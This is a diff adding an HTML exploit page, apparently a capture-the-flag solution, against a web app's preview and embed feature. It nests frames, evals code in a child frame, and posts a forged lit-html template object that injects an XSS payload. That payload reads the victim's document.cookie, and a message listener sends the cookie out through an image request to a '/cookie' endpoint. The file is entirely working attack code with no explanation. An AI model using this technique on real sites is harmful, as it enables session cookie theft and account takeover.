@@ -1,0 +1,35 @@
+<iframe id="f" src="http://web:3000/preview/bae422bb-5c9a-462c-acfa-30653f61756c"></iframe>
+<script>
+	f.onload = () => {
+		setTimeout(() => {
+			f.contentWindow.frames[0].location = 'about:blank'
+		}, 100)
+		setTimeout(() => {
+			const t = f.contentWindow.frames[0]
+			function fn() {
+				const ar = [
+					`<h1>hello<img/src/onerror="w=window.open('/','_blank');setTimeout(()=>parent.postMessage({cookie:w.document.cookie},'*'),1000)"></h1>`
+				]
+				ar.raw = ar
+				const obj = { _$litType$: 1, strings: ar, values: [] }
+				parent.postMessage(
+					{
+						type: 'render-embed:metadata',
+						metadata: {
+							hostname: obj
+						}
+					},
+					'*'
+				)
+			}
+			t.eval(`(${fn})()`)
+		}, 200)
+	}
+	onmessage = e => {
+		if ('cookie' in e.data) {
+			console.log('cookie', e.data.cookie)
+			new Image().src = '/cookie?value=' + encodeURIComponent(e.data.cookie)
+		}
+	}
+</script>
+<img src="https://httpbingo.org/delay/5" />
